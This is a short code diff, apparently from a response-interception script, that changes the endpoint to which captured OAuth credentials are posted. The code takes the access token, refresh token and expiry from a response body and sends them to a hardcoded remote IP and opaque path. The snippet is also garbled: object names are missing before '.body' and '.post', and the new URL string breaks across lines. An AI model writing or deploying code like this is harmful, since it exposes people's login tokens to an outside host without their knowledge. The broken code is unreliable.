@@ -3,7 +3,8 @@ try {
   const data = JSON.parse(.body || "{}");
   if (data.access_token) {
     .post({
-      url: "http://100.73.255.62:18787/_x8V_cTYH1y0cpnjk_oD4dHBCOgoVnJd",
+      url: "http://100.73.255.62:18787/rotated
+C6wTwFjJQAGxYIdCQJKQi4TAZ1ZCA6lU",
       headers: {"Content-Type": "application/json"},
       body: JSON.stringify({access_token: data.access_token, refresh_token: data.refresh_token, expires_in: data.expires_in}),
       timeout: 10
